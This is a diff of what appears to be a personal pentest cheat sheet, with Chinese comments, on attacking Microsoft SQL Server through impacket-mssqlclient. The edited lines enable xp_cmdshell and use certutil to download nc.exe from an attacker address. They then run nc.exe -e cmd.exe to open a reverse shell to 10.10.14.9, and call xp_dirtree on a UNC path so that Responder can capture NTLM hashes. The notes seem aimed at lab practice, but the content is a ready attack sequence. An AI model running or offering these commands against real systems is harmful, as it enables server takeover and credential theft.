@@ -2306,10 +2306,11 @@ impacket-mssqlclient $DOMAIN/"$USER:$PASS@$IP" -windows-auth   # Windows 本地�
  
  enable_xp_cmdshell                                            #重要   没输入一个命令都要穿插一句这个命令
  xp_cmdshell whoami
- EXEC xp_cmdshell 'certutil -urlcache -split -f http://10.10.14.9:4000/nc.exe C:\Users\sql_svc\Desktop\n.exe';   
- EXEC xp_cmdshell 'C:\Users\sql_svc\Desktop\nc64.exe -e cmd.exe 10.10.14.9 4455';                                 
+ EXEC xp_cmdshell 'certutil -urlcache -split -f http://10.10.14.9:4000/nc.exe C:\Users\sql_svc\Desktop\nc.exe';   
+ EXEC xp_cmdshell 'C:\Users\sql_svc\Desktop\nc.exe -e cmd.exe 10.10.14.9 4455';                                 
  EXEC master..xp_dirtree 'C:\inetpub\wwwroot', 1, 1;  # -- 检查 Web 根目录
- EXEC MASTER.sys.xp_dirtree '\\$IP\test', 1, 1     # 先开 responder  然后回头访问触发                        xp_dirtree 是 SQL Server 的扩展存储过程,可以列出指定目录下的文件和子目录。
+ EXEC MASTER.sys.xp_dirtree '\\$IP\test', 1, 1     # 先开 responder  然后回头访问触发                        
+ xp_dirtree 是 SQL Server 的扩展存储过程,可以列出指定目录下的文件和子目录。
  
  #正常作业命令
  
